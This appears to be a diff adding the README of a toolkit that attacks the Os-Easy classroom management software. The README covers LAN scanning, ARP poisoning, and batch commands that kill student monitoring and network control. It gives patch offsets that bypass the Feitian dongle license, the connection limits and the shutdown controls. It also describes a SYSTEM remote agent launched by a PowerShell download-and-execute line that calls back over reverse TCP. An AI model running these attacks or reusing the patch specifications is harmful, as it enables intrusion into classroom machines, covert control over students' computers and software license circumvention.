@@ -1,0 +1,684 @@
+# OsEasy-ToolKit
+
+Os-Easy 多媒体教学系统的协议研究与资产自检工具集。把原先散落在 ghidra/ 下的
+十几个脚本，重组为一个解耦、多模块、可同时以 GUI 与 CLI 运行的项目。
+
+> 仅用于自有或已获书面授权的资产。涉及 ARP 投毒、SYSTEM Agent、远程命令等
+> 攻击性能力，使用前请确认授权边界与法律法规。
+
+- Python 3.8+，默认仅用标准库
+- GUI：tkinter + ttk（Windows 优先 vista，其它平台自动回退 clam/default）
+- 可选依赖：Pillow（真实截屏）、tshark/capinfos 4.x（抓包解析）、root（ARP / netns）、
+  REA + Ghidra（逆向会话）
+
+## 1. 架构
+
+    OsEasy-ToolKit/
+    ├── run_gui.py                 # GUI 启动器
+    ├── pyproject.toml             # 打包/入口点（oseasy, oseasy-gui）
+    ├── oseasy_toolkit/
+    │   ├── core/                  # 协议与网络原语（无 IO 状态）
+    │   │   ├── protocol.py        # 9003 帧编解码、命令名、payload、7777/8555/9100
+    │   │   └── net.py             # 目标解析、UDP/TCP 收发、帧读取器
+    │   ├── catalog/               # 纯数据：命令目录（无逻辑）
+    │   │   ├── commands9003.py    # 9003 快捷命令与载荷映射
+    │   │   ├── mmpc9030.py        # 9030 的 19 条命令 + 5 个预设组合
+    │   │   └── lisshelper8045.py  # 8045 的 6 条命令
+    │   ├── services/              # 网络服务与会话（回调式，不依赖 GUI）
+    │   │   ├── teacher.py         # 9003 伪教师：握手/策略/脚本/重放/广播
+    │   │   ├── student.py         # 9003 伪学生：身份/心跳/截屏/策略/9100 收文件
+    │   │   ├── zero_file.py       # 0x0D 零落地命令通道 + HTTP 回传
+    │   │   ├── mmpc9030.py        # 9030 发送/批量 + Agent 投放/回连/文件/命令
+    │   │   ├── mmpc_regress.py    # 19 条命令全回归（Windows）
+    │   │   ├── lisshelper.py      # 8045 发送/判定/探针（Windows 取证）
+    │   │   ├── arp.py             # ARP 投毒/恢复（原始套接字，不依赖 scapy）
+    │   │   ├── arp_lab.py         # 三 netns 复现 baseline→poison→restore
+    │   │   ├── discovery.py       # 局域网发现：网段/9030/8045/9003/ICMP/ARP + 中文判定
+    │   │   └── scan_cache.py      # 扫描结果缓存（下次打开直接显示上次结果）
+    │   ├── patch/                 # 二进制/内存补丁
+    │   │   ├── tables.py          # 3 方案 + 9 内存 + 10 扩展目标 + MMPC（数据）
+    │   │   ├── pe.py              # PE 解析、core.conf /MD5/ 签名
+    │   │   ├── crypto.py          # Mash + DES-EDE2-CBC + HMAC
+    │   │   ├── engine.py          # 锚点定位/状态/应用/回滚/多文件目标
+    │   │   ├── memory.py          # Windows 进程/模块枚举 + 内存写入
+    │   │   ├── shellcode.py       # 假截图 x86 shellcode + BMP 处理
+    │   │   ├── runtime_unlock.py  # USB / OeNetLimit 运行时解锁
+    │   │   ├── broadcast.py       # MultiClient 广播窗口化（B/C/E 方案）
+    │   │   └── verify.py          # 离线状态校验报告
+    │   ├── capture/pcap.py        # tshark 解析 9003/7777/8555/9100/ARP/TLS
+    │   ├── analysis/              # 逆向产物查询
+    │   │   ├── rea.py             # REA MCP 客户端 + 文件队列 daemon
+    │   │   ├── pc2.py / q.py      # JSONL 查询（show/grep/calls/stats）
+    │   │   ├── index_decompiled.py# 调用图/字符串 xref/API 使用索引
+    │   │   ├── make_catalog.py    # 逐函数 Markdown 目录
+    │   │   ├── reach.py           # 调用图可达性
+    │   │   └── peinfo.py          # 导出/导入/延迟导入/PDB
+    │   ├── gui/                   # tkinter + ttk
+    │   │   ├── theme.py           # vista → clam 回退
+    │   │   ├── widgets.py         # 日志面板、动态表单、命令表、后台队列
+    │   │   ├── tabs_9003.py       # 教师 / 学生
+    │   │   ├── tabs_net.py        # 9030（命令 + Agent）/ 8045 / ARP
+    │   │   ├── tabs_patch.py      # 补丁总控 + 6 个工具子页
+    │   │   ├── tabs_tools.py      # 抓包 / 分析 & REA
+    │   │   ├── scan_dialog.py     # 扫描对话框：结果缓存/排序/导出/中文详情
+    │   │   └── app.py             # 主窗口 / 菜单 / 状态栏
+    │   └── cli.py                 # oseasy 子命令
+    ├── tests/smoke.py             # 28 项端到端自检
+    └── docs/ARCHITECTURE.md
+
+解耦规则：
+
+1. core/catalog 不 import services/gui；services 不 import gui；GUI 只做编排。
+2. 所有长任务通过回调（on_log/on_frame/on_session）回报，GUI 用后台队列回主线程。
+3. 补丁数据与补丁逻辑分离：新增补丁改 patch/tables.py，执行器不变。
+4. 不写死主机路径；REA 节点/入口由环境变量 REA_NODE/REA_ENTRY 覆盖。
+
+## 2. 功能与迁移对照
+
+| 原文件 | 现位置 | 说明 |
+|---|---|---|
+| oseasy_9003_proto.py | core/protocol.py | 帧/命令/payload/TLV 全量迁入 |
+| tools/fake_teacher_9003.py + fake_teacher_gui.py | services/teacher.py + gui/tabs_9003.py | 两套实现合一，保留抓包逐字节载荷 |
+| tools/fake_student_9003.py + fake_student_gui.py | services/student.py | 身份/心跳/0x57 应答/策略/截屏/9100 |
+| tools/zero_file_cmd_9003.py | services/zero_file.py | 0x0D + HTTP/SMB 回传 |
+| tools/mmpc9030_gui.py 与 .bak | catalog/mmpc9030.py + services/mmpc9030.py | 19 条命令、批量、回包 |
+| tools/mmpc9030_rce_demo.py 与 _rce_gui.py | services/mmpc9030.py（Agent 部分） | 投放、反连、截图/文件/命令 |
+| tools/mmpc_regress.py | services/mmpc_regress.py | 19 条全回归 |
+| lisshelper8045_probe.py + tools/lisshelper8045_gui.py | services/lisshelper.py | 6 条命令 + 探针 + 判定 |
+| tools/arp_teacher_poison.py | services/arp.py | 改为原始套接字，不再依赖 scapy |
+| tools/arp_lab_test.py | services/arp_lab.py | netns 实验原样保留 |
+| OsEasyPatchTool.py 与 outputs/patchtool/* | patch/* | 方案/内存/扩展目标/密码/假截图 |
+| tools/patch_broadcast_window.py | patch/broadcast.py | B/C/E 方案与逐点校验 |
+| tools/pcap_oseasy.py | capture/pcap.py | 原解析器迁入 |
+| tools/rea/*、outputs/*/q.py | analysis/* | REA 客户端/daemon 与 JSONL 查询 |
+
+功能覆盖：
+
+- 9003：帧编解码、握手（24/116/11/111/28/45）、策略 500、黑屏/文本/键盘锁/配置、
+  远程命令 0x0D、路径查询 0x58、心跳、屏幕 JPEG、7777 广播、脚本 plan、pcap 重放、
+  自定义帧、文件分发 TLV。
+- 9030：19 条命令（单项/批量/回包）、5 个预设组合（含停止网络管控）、单命令输出回传、SYSTEM Agent
+  （目标端可选 PowerShell 或 Python 3.8 模式）
+  （投放、信息、目录、截图、上传/下载、命令执行、增删改复制）、全命令回归。
+- 8045：6 条命令、回包契约判定、探针（监听者/进程快照/副作用/结果导出）。
+- 补丁：3 个文件方案、9 条内存 patch、10 个扩展目标、MMPC 文件 patch、
+  密码读取/写入（自动重签）、USB/网络解锁、假截图 shellcode、广播窗口化、离线校验。
+- ARP：投毒/恢复、dry-run、netns 三段实验。
+- 发现：本机网段识别、ICMP/TCP/9030/8045 协议指纹、ARP 补 MAC、并发扫描、
+  GUI 勾选后回填批量。
+- 抓包：analyze/small/dissect9003/media，产出 summary/REPORT。
+- 分析：JSONL 查询/索引/目录/可达性、PE 信息、REA daemon 与工具调用。
+
+## 3. 运行
+
+### GUI
+
+    python3 run_gui.py
+    # 或
+    python3 -m oseasy_toolkit gui
+
+页签：9003 教师、9003 学生、9030 命令/Agent、8045 LissHelper、ARP 二层、
+补丁、抓包、分析/REA。状态栏显示主题与 Python 版本；退出会停掉运行中的服务。
+
+### CLI 示例
+
+    # 9003：伪教师 + 握手 + 策略；伪学生
+    python3 -m oseasy_toolkit teacher --listen 0.0.0.0:9003 --handshake --policy clear
+    python3 -m oseasy_toolkit student --server 192.168.1.200:9003 --heartbeat 5
+
+    # 9030 / 8045
+    python3 -m oseasy_toolkit mmpc --type desktop-type --reply
+    python3 -m oseasy_toolkit mmpc --type set-teaAndStu-ip --field teaIp=10.0.0.1 --field stuIp=10.0.0.2
+    python3 -m oseasy_toolkit liss --probe
+    python3 -m oseasy_toolkit mmpc-regress ./regress_out      # 仅 Windows
+
+    # 补丁：先看状态，再应用/还原
+    python3 -m oseasy_toolkit patch --dir "C:\Program Files\Os-Easy" --verify
+    python3 -m oseasy_toolkit patch --dir ... --apply max_connect,stu_exit_pwd
+    python3 -m oseasy_toolkit patch --dir ... --restore max_connect
+    python3 -m oseasy_toolkit patch --dir ... --crypto-read --conf .../core.conf
+
+    # 抓包 / 分析
+    python3 -m oseasy_toolkit pcap analyze capture.pcapng -o out
+    python3 -m oseasy_toolkit decompiled stats --jsonl decompiled.jsonl
+    python3 -m oseasy_toolkit decompiled grep --jsonl decompiled.jsonl --query "recv"
+    python3 -m oseasy_toolkit peinfo Teacher.exe
+    python3 -m oseasy_toolkit rea daemon --target Teacher.exe --workdir rea_work
+    python3 -m oseasy_toolkit rea call --workdir rea_work --tool list_procedures
+
+### 打包交付
+
+一条命令产出可直接分发的 zip（源码 + 文档 + 测试，自动排除缓存/备份/dist 自身）：
+
+    python3 scripts/package.py            # → dist/OsEasy-ToolKit-v<版本>-<时间>.zip
+    python3 scripts/package.py --list     # 只列出将打包的文件
+    python3 scripts/package.py --out /tmp/x.zip
+
+输出包含：
+
+- `OsEasy-ToolKit-v1.0.0-<时间戳>.zip`：带时间戳的版本包
+- `OsEasy-ToolKit-latest.zip`：同一内容、稳定文件名，便于反复下载
+- `*.zip.sha256`：SHA256 校验文件（`sha256sum -c` 可直接验）
+
+包内顶层目录为 `OsEasy-ToolKit/`，解压后 `python3 run_gui.py` 即可运行；
+`BUILD-INFO.txt` 记录版本、打包时间、文件数与入口。
+
+## 4. 界面预览
+
+9003 教师页（Linux clam 主题；Windows 自动使用 vista）：
+
+![9003 教师](docs/screenshot-teacher.png)
+
+9030 命令页（左：19 条命令；中：动态参数与报文预览；右：收发日志）：
+
+![9030](docs/screenshot-9030.png)
+
+SYSTEM Agent 页（投放条 + 命令终端 / 文件浏览 / 会话日志）：
+
+![Agent](docs/screenshot-agent.png)
+
+文件浏览（双击进入/下载、自动带出大小、上传到当前目录、传输进度）：
+
+![Agent 文件浏览](docs/screenshot-agent-files.png)
+
+补丁页（可勾选体检表 + 筛选/搜索 + 详情面板 + 应用进度 + 备份管理 + 内存 patch 等工具页）：
+
+![补丁](docs/screenshot-patch.png)
+
+8045 命令页（同样支持批量目标）：
+
+![8045](docs/screenshot-8045.png)
+
+局域网扫描对话框（扫描完成后手动勾选，支持“仅 Os-Easy”）：
+
+![扫描](docs/screenshot-scan.png)
+
+## 5. 批量目标（9030 / 8045）
+
+“批量”只用于**无状态 UDP 命令总线**：9030 与 8045。9003 是长连接会话（教师/学生各一条），
+ARP 针对单个受害机，都不使用批量字段。
+
+### 语法
+
+- 分隔符：逗号、分号、空格、换行
+- 范围（末段简写）：10.0.0.5-20
+- 范围（整段）：10.0.0.5-10.0.0.9
+- 倒序自动翻转：10.0.0.20-18 等价于 18..20
+- 保序去重：重复目标只发一次
+- 只填主机/IP，**不含端口**；端口由固定协议端口或 CLI 的 --port 指定
+
+示例：
+
+    192.168.1.10-20, 192.168.1.30; 192.168.1.40
+    10.0.0.5-10.0.0.9
+
+### GUI
+
+9030 页左侧“批量(可空)”与 8045 页同名输入框：留空则使用上方“目标”单机；
+填写后下方提示“将发送到 N 个目标”，点“发送到批量”。
+
+- 9030/8045 页的“扫描局域网…”按钮会把勾选结果直接填入本字段
+- **“批量并发”默认 16**：并发只发生在“主机之间”，同一台机器上的预设步骤仍严格按序；
+  50 台跑「停止网络管控」旧版串行约 130 s，现在约 5~10 s（受网络与目标响应影响）。
+- 批量/预设完成后日志给出总耗时与成功/失败统计，便于判断是否有机器没收到。
+- 报文只构造一次，逐目标各发一个 UDP 数据报
+- 全程后台线程执行，界面不卡；日志逐目标打印结果，最后给“成功/失败/回包”与总耗时
+- 单条“发送”与“安全探测”同样是异步的：点完立即返回，结果稍后出现在日志里
+- “等待回包”只对目录中声明会回包的命令生效，超时按每个目标独立计算
+- 9030 高危/极高危命令仍需勾选“已获授权”
+
+### CLI
+
+    # 9030：对 .10-.20 与 .30 发 desktop-type，并收集回包
+    python3 -m oseasy_toolkit mmpc --targets "192.168.1.10-20,192.168.1.30"         --type desktop-type --reply
+
+    # 自定义端口（实验室/端口转发场景）
+    python3 -m oseasy_toolkit mmpc --targets "127.0.0.1-3" --port 19030 --type desktop-type
+
+    # 8045：对一段地址发 can-broadcast（无回包命令）
+    python3 -m oseasy_toolkit liss --targets "10.0.0.5-10.0.0.9" --type can-broadcast
+
+输出形如：
+
+    [1/12] 192.168.1.10 → desktop-type (23 B)
+        <- non-vdi
+    [2/12] 192.168.1.11 → desktop-type (23 B)
+        <- 无回包（超时）
+    汇总: 12 个目标，成功 12，失败 0，回包 1
+
+### 语义与限制
+
+- 同一份 payload 广播到全部目标；9003 的 1023 字节上限、8045 的 1024 字节上限不变
+- 回包类命令采用“收到首个回包后再留 50 ms”的策略，不再空等到整段超时；
+  因此有应答的主机几乎瞬时返回，超时只发生在真正不回包的主机上
+- 回包按来源地址归因，日志里显示 from；若网络存在 NAT/多宿主，来源可能与目标不一致
+- 批量不支持“每目标不同端口/不同参数”；需要逐目标差异化时请写脚本调用
+  core.net.parse_targets 与 services.mmpc9030.send_targets
+- CLI 的 --targets 会覆盖 --host；--probe（8045）仍按单个 --host 运行
+
+编程接口：
+
+    from oseasy_toolkit.core.net import parse_targets
+    from oseasy_toolkit.services.mmpc9030 import send_targets
+    hosts = parse_targets("10.0.0.5-7")
+    rows = send_targets(hosts, {"type": "desktop-type"}, want_reply=True)
+    for host, res in rows:
+        print(host, res["replies"])
+
+### 9030 预设组合
+
+9030 页发送按钮下方是“预设组合”，按组合整体风险要求授权/二次确认，执行时可“停止预设”。
+
+| 预设 | 步骤 | 风险 | 恢复方式 |
+|---|---|---|---|
+| 安全探测 | desktop-type → terminal-mac → idv-terminal-mac（后台执行，不阻塞界面） | 低 | 无需 |
+| 学生端退出 | quit-daemon → kill-student | 高 | 发 daemon 或重启 MMPC |
+| 恢复守护 | daemon | 中 | — |
+| SYSTEM 验证 | killallproc 写 C:\oe_test_9030.txt（whoami/ver） | 极高 | 删除测试文件 |
+| 停止网络管控 | quit-daemon → kill-deviceControl → killallproc(sc stop oenetlimit) | 高 | daemon；sc start oenetlimit 或重启目标机 |
+
+“停止网络管控”的执行逻辑：
+
+1. quit-daemon 关闭学生端守护/保护，避免看门狗把 DeviceControl 再拉起来；
+2. kill-deviceControl 终止当前 DeviceControl 进程；
+3. killallproc 把 sc stop oenetlimit 写入 kill3.bat，以 SYSTEM 身份执行，停止 OeNetLimit 服务。
+
+步骤间隔 0.8s，确保前一步生效后再执行下一步；恢复时先发 daemon，再按需 sc start oenetlimit。
+
+CLI：
+
+    python3 -m oseasy_toolkit mmpc --list-presets
+    python3 -m oseasy_toolkit mmpc --preset stop-net-control \
+        --targets "192.168.1.10-20" --yes
+
+预设与批量共用目标语法；高/极高风险预设 CLI 需加 --yes 表示已获授权。
+
+## 6. 局域网扫描与勾选
+
+9030 页与 8045 页工具栏都有“扫描局域网…”；扫描完成后在结果表里手动勾选，
+点“使用选中 (N)”把 IP 回填到“批量(可空)”，再点“发送到批量”。
+
+### 结果缓存
+
+**扫完不用点“使用选中”，直接关掉也不会丢**：结果自动写入 `~/.oseasy_toolkit/scan_cache.json`
+（目录可用环境变量 `OSEASY_CACHE_DIR` 覆盖），下次打开扫描页直接展示上次结果并标注扫描时间；
+只有再点「开始扫描」才会重新扫。顶栏「清除缓存」只删本地记录，不影响扫描。
+
+### 扫描方式（可按需选，默认 9030 寻呼）
+
+| 模式 | 行为 | 254 台 / 64 并发的量级 | 适用 |
+|---|---|---|---|
+| `9030 寻呼`（默认） | 只向 9030 发一条查询，收到应答即判定在网 | ≈2 s | 判断在线最快最省 |
+| `8045 寻呼` | 只向 8045 发查询（LissHelper 应答即在网） | ≈2 s | 只关心 LissHelper |
+| `Os-Easy 三重指纹` | 9030 + 8045 + 9003 | ≈3 s | 需区分组件类型 |
+| `综合` | ping + 三重指纹 + ARP 兜底 | ≈8 s | 需要最全信息 |
+| `仅 ping` | 只发 ICMP（系统 ping，无需 root） | ≈4 s | 只想看存活 |
+| `仅 ARP` | 只读本机 ARP 缓存，不发包 | <1 s | 即时查看、零流量 |
+
+网段识别：Linux 读 `ip -4 addr`，Windows 读 `ipconfig`，默认取包含本机 IP 的 /24。
+
+### 结果列的含义
+
+| 列 | 含义 |
+|---|---|
+| 判定 | `Os-Easy 终端` / `在线（未识别）` / `仅 ARP` |
+| 依据 | 这次靠哪几种证据认定：`9030`、`8045`、`9003`、`ICMP`、`ARP` |
+| 置信度 | 协议应答=高；ICMP=中；仅 ARP=低 |
+| 详情 | 中文解释，例如 `9030 应答 non-vdi（本地桌面（非 VDI））`、`8045 应答 failed（LissHelper 在运行，但未加载 LISS SDK）`、`9003 可连接（教师端主通道）` |
+
+更完整的词表在扫描对话框顶栏「说明」里。
+
+### 注意事项
+
+- **9003 探测会自动跳过本机 IP**：教师端按“对端 IP”记节点，同一 IP 再连一次会踢掉该 IP 上的已有会话
+  （约 1~2 秒掉线）。跳过自身即可避免这种自伤；如需探测其它机器 9003，请自己确认不影响其会话。
+- 9030 / 8045 寻呼只做一次问答，不改变任何状态，可安全使用。
+- 仅 ARP 模式的结果可能含过期条目（缓存未老化）。
+
+### GUI 操作
+
+- 单击行首“选”列切换勾选；双击整行也可切换；`Ctrl+A` 全选
+- 按钮：全选 / 清空选择 / 仅 Os-Easy / 复制 IP / 导出…（CSV·JSON）/ 清除缓存
+- 表头可点击排序（IP / 延迟 / 判定 / 依据…）
+- 扫描在后台执行，可“停止”；进度条给出已扫数量与预计剩余时间
+- 必须先勾选“仅扫描已授权网段”
+
+### CLI
+
+    # 默认用 9030 寻呼扫整个 /24（最快）
+    python3 -m oseasy_toolkit scan --cidr 192.168.1.0/24
+
+    # 只找 Os-Easy，并输出每行一个 IP
+    python3 -m oseasy_toolkit scan --cidr 192.168.1.0/24 --mode os-easy --print-hosts --yes
+
+    # 扫描结果直接管道给 9030 批量
+    TARGETS=$(python3 -m oseasy_toolkit scan --cidr 192.168.1.0/24 \
+        --os-easy-only --print-hosts --yes)
+    python3 -m oseasy_toolkit mmpc --targets "$TARGETS" --type desktop-type --reply
+
+    # 保存 JSON（含 MAC/延迟/依据/详情）
+    python3 -m oseasy_toolkit scan --cidr 192.168.1.0/24 --json scan.json --yes
+
+参数：`--mode` 取 `udp9030|udp8045|os-easy|auto|icmp|arp`（默认 `udp9030`）；
+`--targets` 可代替 `--cidr`（支持逗号与范围）；`--timeout` 默认 0.7s；
+`--workers` 默认 64；`--mmpc-port/--liss-port/--teacher-port` 便于实验环境。
+
+### 限制
+
+- 默认上限 1024 个地址（约 /22）；更大的网段会被拒绝，请拆分后扫描
+- ICMP 被防火墙拦截时，仍可能通过 9030/8045/9003 或 ARP 发现
+- 协议探测会向目标发送少量 UDP/TCP 报文；只对授权网段使用
+- Windows 的 ipconfig 解析在双网卡/双语系统上可能不完整，可手动填 CIDR
+
+## 7. 补丁页（文件 / MMPC / 内存）
+
+补丁页由三部分组成：顶部体检表（文件方案、扩展目标、MMPC 文件 patch）、右侧详情与日志、
+底部工具页（内存 patch / 备份管理 / 密码 / 解锁 / 假截图 / 广播窗口化）。
+
+### 体检表
+
+- 点行**任意位置**即切换勾选（☑/☐），双击或在右栏查看详情；空格也可切换当前行
+- 列：状态 / 名称 / 类型 / 目标文件 / 备注（重启生效、需先停服务等）
+- 顶部筛选：全部 / 未修改 / 已修改 / 文件缺失 / 异常；右侧搜索框匹配名称、键名、文件名与说明
+- 「全选可应用」只勾状态为“未修改”的项，已修改与文件缺失自动排除
+- 状态颜色：未修改=蓝、已修改=绿、缺失或字节不符=红
+- 报告带缓存（以每个目标文件的 mtime/size 为签名）：勾选、筛选、切换不再重复读盘，
+  文件被应用/还原或外部修改后自动重算
+
+### 应用 / 还原
+
+1. 勾选后点「应用选中」，先弹清单预览：将改哪些文件、是否含“需先停 MMPC 服务”的项；
+2. 后台逐项执行，进度条显示 `x/N`，每完成一项即回写该行状态；
+3. 结束给出汇总（成功 N、失败 M 并列出失败键名），失败项标红；
+4. 「还原选中」用 `.bak` 覆盖回原文件，同样走后台与进度；
+5. 首次应用自动生成 `<文件>.bak`，可用「备份全部回滚」一次性回滚目录内所有备份。
+
+### 备份管理
+
+- 列出目录下全部 `.bak`：大小、时间、原文件是否还在
+- 支持回滚选中备份、删除选中备份（删除后不可再回滚）
+- CLI 对应：`--backups` 与 `--rollback-all`
+
+### 内存 patch（运行时）
+
+内存 patch 通过 `OpenProcess` + `ReadProcessMemory`/`WriteProcessMemory` 直接改目标进程代码，
+**重启进程即失效**，不落盘、不需要停服务。9 条规格见
+[catalog 数据表](oseasy_toolkit/patch/tables.py)（`MEM_PATCHES`）。
+
+GUI：内存 patch 子页 → 勾选多行 → 「启用选中」/「还原选中」；表格显示
+进程、模块、**文件偏移（RVA 映射）、锚点命中次数**，并标出模块缺失项。
+
+CLI：
+
+    python3 -m oseasy_toolkit patch --mem ⑥          # 启用
+    python3 -m oseasy_toolkit patch --mem-restore ⑥  # 还原
+    python3 -m oseasy_toolkit patch --list           # 查看全部规格
+
+    # 体检 / 导出 / 批量（不含需停服务的 MMPC 文件 patch）
+    python3 -m oseasy_toolkit patch --dir ... --verify
+    python3 -m oseasy_toolkit patch --dir ... --export report.json
+    python3 -m oseasy_toolkit patch --dir ... --apply-safe --dry-run   # 只预览
+    python3 -m oseasy_toolkit patch --dir ... --apply-safe             # 实际应用
+    python3 -m oseasy_toolkit patch --dir ... --backups                # 列出备份
+    python3 -m oseasy_toolkit patch --dir ... --rollback-all           # 全部回滚
+
+### 多点补丁（⑦ 连接数 / ⑨ 关机拦截）
+
+有些限制不是"一条跳转"能关掉的。两份逆向报告：
+[maxconnect.md](docs/analysis/maxconnect.md)、[noshutdown.md](docs/analysis/noshutdown.md)。
+
+| 补丁 | 写入点 | 为什么需要多点 |
+|---|---|---|
+| ⑦ 连接数上限 | RVA 0x9F520：jge → NOP×6；RVA 0x9E22B：jnz +0x60 → jmp +0x74 | 状态型限制：进程一旦进入"拒绝泵"自循环，只改接受链的 jge 不会恢复（那段代码已不再被调度） |
+| ⑨ 关机拦截 | RVA 0xA9660：入口 → xor eax,eax; ret；锚点起于 RVA 0xA977F、在 0xA9784 处把 call shutdown 解析器改 NOP×5 | 关机走 shutdown.exe、重启走 ExitWindowsEx，是两条独立链，必须分别封 |
+
+行为约定：
+
+- 启用一条内存补丁会**自动打全部写入点**，日志按 [1/2]、[2/2] 逐点显示；
+- 任一写入点失败即整体判失败（fail-closed），不会留下"半打"状态；
+- 同名进程多开时对**每个 PID** 依次处理（日志标注"多实例，逐个处理"）；
+- 文件 patch 的 ⑨ 也已同步补上 shutdown.exe 调用点，两条链一起封。
+
+### 关机 / 重启 / 重启外壳：三条不同链路
+
+逆向结论见 [shutdown-restart-chains.md](docs/analysis/shutdown-restart-chains.md)。
+
+| 9003 命令 | 学生端处理 | 实际动作 |
+|---|---|---|
+| 0x28（关机） | 0x4A6A30 → 0x4A9750 | SYS_RunCommand(0, "shutdown -s -t 1") → shutdown.exe |
+| 0x27（重启） | 0x4A64B0 → FUN_4a9660(0) | ExitWindowsEx(0x6, 0) |
+| 0x0D 远程命令名为 ReStart | 0x4A64F0 → FUN_4a9660 | 同上（ExitWindowsEx 重启） |
+| 0x29（重启外壳） | 0x494E89 内联分支 | taskkill explorer + 重新拉起 explorer.exe |
+
+由此可解释实测现象：**IFEO 劫持 shutdown.exe 只拦得住 0x28，拦不住 0x27**；而 ⑨ 的两个站点分别封锁
+0x27/0x0D-ReStart（0xA9660）与 0x28（0xA9784）。0x29 只重启外壳、不重启整机，不在补丁范围内。
+
+> 修正记录：上一版把第二个关机点打在 RVA 0xA9775（那是 call 0x4A7410 的**回执**调用），
+> 真正的 shutdown 调用在 RVA 0xA9784（call 0x4A74D0）。已在数据表中改正。
+
+### 加密狗（Feitian ET99）
+
+教师端三重授权（狗 / 授权文件 / 云端），狗是 **Feitian ET99 USB**（VID 0x096E、PID 0x0303），
+驱动层 FT_ET99_API.dll、业务层 EncryptImpLib.dll。逆向报告：
+[dongle-teacher-flow.md](docs/analysis/dongle-teacher-flow.md)、[dongle-auth-state.md](docs/analysis/dongle-auth-state.md)。
+
+Teacher 侧状态机（Teacher.exe FUN_0055a900，状态由 EncryptImpLib 回调传入，读不到返回值）：
+
+| state | 行为 |
+|---|---|
+| 0 | 弹"未找到加密狗，请与厂家联系" |
+| 1 | 试用（弹"仅支持 5 个学生机链接"类提示） |
+| 2 | 静默放行（有效授权） |
+| 3 | 弹"加密狗授权无效，程序即将自动关闭"，随后 **TerminateProcess 自杀** |
+
+弹窗路径还会 EnableWindow(主窗口, FALSE)，所以"弹窗但进程活着"依然无法操作 —— 这就是
+"错误 patch 狗 → 强制激活、进不去"的真实机制（不是写标志位）。
+
+本工具新增两个补丁（文件方案与内存补丁同款）：
+
+- ⑱ dog_callback_stub：把 Teacher 注册给 EncryptImpLib 的回调指针 0x0055A900 改指到文件里已有的
+  xor eax,eax; ret 桩（0x5CDA40），不弹窗、不禁用主窗口、也不动狗检测函数；
+- ⑲ dog_no_selfkill：把 FUN_0055a900 里 state==3 分支的 call TerminateProcess 改成 NOP
+  （弹窗可能仍出现，作为兜底/诊断用）。
+
+组合建议：⑱（或文件方案 dog_callback_stub）解决"进不去"；无狗时点数上限由试用态决定，
+再用 ⑦ / 文件方案 max_connect 解除。**⑱ 属实验性补丁**：桩化后 Teacher 拿不到狗状态，
+个别初始化可能被跳过，请先在小范围实测登录与主界面功能，异常时改用 ⑲ 观察。
+
+### 已修正的规格错误（数据表）
+
+这些是**数据表里的地址错误**，不是工具逻辑问题；修正后对应补丁才真正生效：
+
+| 补丁 | 旧值 | 修正值 | 原因 |
+|---|---|---|---|
+| ⑨ 关机（第二站点） | rva 0xA9784 | rva 0xA977F（anchor_off 5） | 0xA9784 是 call 指令本身，锚点从 0xA977F 的 push 开始 |
+| ⑬ 停止截屏 | rva 0x2C886 | rva 0x2C87F | 取成了锚点内部 jnz 的位置，漏算 anchor_off 的 7 字节 |
+| ⑭ 不锁键鼠 | rva 0x1A210 | rva 0x1AE10 | 误用文件偏移（差 0xC00 节映射） |
+| ⑯ 广播窗口化 | rva 0x193D7 | rva 0x19FD7 | 同上 |
+| ⑰ 不切桌面 | rva 0xEF5A | rva 0xFB5A | 同上 |
+| ⑧ 退出密码 | 锚点 558bec6aff681caf5600 | 558bec6aff68 | 锚点含 push 绝对地址，ASLR 后被重定位 |
+| ⑨ 关机（站点2） | 锚点 68c87c5800e847ddffff @0xA977F | e847ddffff @0xA9784 | 同上（push "shutdown -s -t 1" 地址） |
+| ⑱ 狗回调 | 锚点 c785e4f7ffff00a95500 | c785e4f7ffff（anchor_off=6） | 同上（mov imm32 回调地址） |
+
+自检里新增 **内存站点 rva/锚点一致**：遍历所有内存补丁站点，校验“样本 rva 处必须正好是锚点起点、
+rva+anchor_off 处必须是 orig”。这类错误以后会被测试直接挡住。
+
+### 执行流程
+
+1. 按 `proc` 找 PID（Toolhelp 快照；同名多实例时逐个处理）；
+2. 按 `module` 取模块基址（Toolhelp，失败时回退 psapi；64 位宿主枚举 32 位进程会叠加
+   `TH32CS_SNAPMODULE32`）；
+3. 读内存校验锚点 → 校验入口特征（`sanity`）→ `VirtualProtectEx` → 写补丁 → 回读验证；
+4. 已是目标态时跳过（幂等），可随时「还原」写回原始字节。
+
+### 排错
+
+| 日志 | 含义 | 处理 |
+|---|---|---|
+| `仅支持 Windows（当前平台: ...）` | 在 Linux/macOS 上点了内存 patch | 只能在 Windows 目标机运行 |
+| `未找到 MMPC.exe 进程` | 目标进程未运行 | 先启动学生端/教师端对应进程 |
+| `未找到模块 xxx（是否已加载？）` | 进程在但模块未加载 | 等进程完全起来，或确认版本 |
+| `锚点不匹配！`（同一文件在磁盘上比对却正常） | **锚点里含绝对地址立即数**，ASLR 重定位后变了 | 改用不含绝对地址的锚点（函数头 / call rel32 / 寄存器寻址），见"已修正的规格错误" |
+| `锚点不匹配！`（磁盘也不匹配） | 客户端版本不同 | 用 `--list` 核对版本，必要时重算规格 |
+| `OpenProcess 失败 (error=0x00000005)` | 权限不足 | 以管理员运行，服务进程需 SYSTEM |
+| `has no attribute 'mem_patch_full'` | 入口缺失（旧版本缺陷，已修复） | 更新到当前版本；`tests/smoke.py` 已加接口完整性回归 |
+
+---
+
+## 8. SYSTEM Agent（远程会话）
+
+投放后在目标机以 SYSTEM 身份建立一条反向 TCP 会话，用于取证与运维：执行命令、浏览/传输文件、
+截图。GUI 与 CLI 共用 [services/agent.py](oseasy_toolkit/services/agent.py)，
+投放报文仍是 9030 的 `killallproc`。
+
+### 一键投放
+
+1. 勾选「已获授权」，填目标 IP；
+2. 点「投放 Agent」（端口自动挑选，无需手工指定）；
+3. 状态灯按 `投放中 → 等待反连 Ns → 已连接` 变化，反连成功即自动连接、自动列出当前目录。
+
+需要固定端口时取消「自动端口」，填脚本 HTTP / 回传 HTTP / 反连；状态栏会显示实际使用的三个端口。
+「取消」停止本次投放并关闭本地服务；「断开」结束会话（可再投放）。
+
+### 目标端模式：PowerShell / Python
+
+投放条上有「目标端模式」，两种模式的**链路完全相同**（本机 HTTP 分发 → 9030 killallproc 拉起 →
+目标端回连），只是目标端用哪个解释器跑脚本：
+
+| | PowerShell（默认） | Python |
+|---|---|---|
+| 依赖 | 系统自带 PowerShell 5.1+ | 目标机 PATH 里有 python（3.8+） |
+| 启动命令 | `IEX((New-Object Net.WebClient).DownloadString(...))` | `python -c "import urllib.request;exec(...)"` |
